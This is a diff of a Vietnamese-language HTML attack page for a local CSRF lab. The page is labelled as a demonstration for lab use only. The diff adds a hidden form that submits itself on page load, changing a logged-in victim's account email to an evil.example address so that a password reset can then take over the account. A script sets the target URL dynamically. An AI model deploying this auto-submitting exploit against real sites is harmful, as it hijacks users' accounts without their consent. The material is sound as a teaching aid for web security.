@@ -8,34 +8,55 @@
 </head>
 <body>
 <main class="page">
-    <p class="warning">Trang minh họa kỹ thuật. Không phải website thật.</p>
+    <p class="warning">Trang minh họa kỹ thuật tấn công CSRF. Không phải website thật. Chỉ dùng trong lab.</p>
 
     <h1>Nội dung hấp dẫn</h1>
-    <p>Đây là một trang khác trên cùng máy, chạy ở cổng 8088. Trang không có quyền truy cập cookie của ứng dụng nhưng có thể gửi biểu mẫu tới ứng dụng ở cổng 8080.</p>
+    <p>Đây là một trang do kẻ tấn công kiểm soát, chạy ở cổng 8088 — khác nguồn gốc với ứng dụng blog ở cổng 8080. Trang không đọc được cookie của ứng dụng, nhưng trình duyệt vẫn tự đính kèm cookie phiên khi gửi biểu mẫu sang ứng dụng.</p>
 
     <section class="card">
-        <h2>Biểu mẫu gửi yêu cầu đổi email</h2>
-        <p>Khi người dùng đang đăng nhập, trình duyệt sẽ gửi cookie phiên kèm yêu cầu này.</p>
+        <h2>Kịch bản khai thác (tự động)</h2>
+        <p>Ngay khi nạn nhân (đang đăng nhập ở cổng 8080) mở trang này, một biểu mẫu ẩn <strong>tự gửi ngầm</strong> yêu cầu đổi email tài khoản sang địa chỉ do kẻ tấn công kiểm soát — nạn nhân không hề bấm nút nào.</p>
+        <p class="hint">Mục tiêu: chiếm địa chỉ email để sau đó khởi động quy trình đặt lại mật khẩu và chiếm tài khoản.</p>
+        <p id="status" class="status">Đang gửi yêu cầu ngầm…</p>
 
-        <form method="post" action="http://localhost:8080/account/email">
-            <label for="email">Email mới</label>
-            <input id="email" name="email" type="email" value="attacker@gocnho.example" required>
-            <button type="submit">Gửi yêu cầu</button>
+        <!-- Biểu mẫu CSRF: không có mã chống giả mạo, tự gửi khi trang tải.
+             action được đặt động theo host phục vụ trang này nên chạy được cả
+             khi mở từ máy host (localhost) lẫn từ máy khác như Kali (192.168.x.x). -->
+        <form id="csrf-form" method="post">
+            <input type="hidden" name="email" value="chiem-tai-khoan@evil.example">
         </form>
-
-        <p class="hint">Sau khi gửi, quay lại ứng dụng và kiểm tra trang tài khoản.</p>
     </section>
 
     <section class="card">
         <h2>Điều kiện thực hiện</h2>
         <ul>
-            <li>Ứng dụng chạy tại <code>http://localhost:8080</code>.</li>
-            <li>Trang này chạy tại <code>http://localhost:8088</code>.</li>
-            <li>Tài khoản đang đăng nhập trong cùng trình duyệt.</li>
+            <li>Ứng dụng chạy tại <code>http://localhost:8080</code> ở cấu hình có lỗi (không kiểm tra mã CSRF, cookie không đặt <code>SameSite=Strict</code>).</li>
+            <li>Trang tấn công này chạy tại <code>http://localhost:8088</code>.</li>
+            <li>Nạn nhân đang đăng nhập ứng dụng trong cùng trình duyệt.</li>
         </ul>
+        <p class="hint">Sau khi trang tự gửi, mở <a id="acct-link" href="#">trang tài khoản</a> của nạn nhân để thấy email đã bị đổi.</p>
     </section>
 
-    <p><a href="http://localhost:8080/">Mở ứng dụng mục tiêu</a></p>
+    <p><a id="app-link" href="#">Mở ứng dụng mục tiêu</a></p>
 </main>
+
+<script>
+    // Ứng dụng mục tiêu ở cùng host với trang này, cổng 8080.
+    var APP = location.protocol + '//' + location.hostname + ':8080';
+    document.getElementById('csrf-form').action = APP + '/account/email';
+    document.getElementById('acct-link').href = APP + '/account';
+    document.getElementById('app-link').href = APP + '/';
+
+    // Tự động gửi biểu mẫu CSRF ngay khi trang tải xong.
+    window.addEventListener('load', function () {
+        try {
+            document.getElementById('csrf-form').submit();
+            document.getElementById('status').textContent =
+                'Đã gửi yêu cầu đổi email ngầm tới ' + APP + '. Kiểm tra trang tài khoản của nạn nhân.';
+        } catch (e) {
+            document.getElementById('status').textContent = 'Không gửi được yêu cầu.';
+        }
+    });
+</script>
 </body>
 </html>
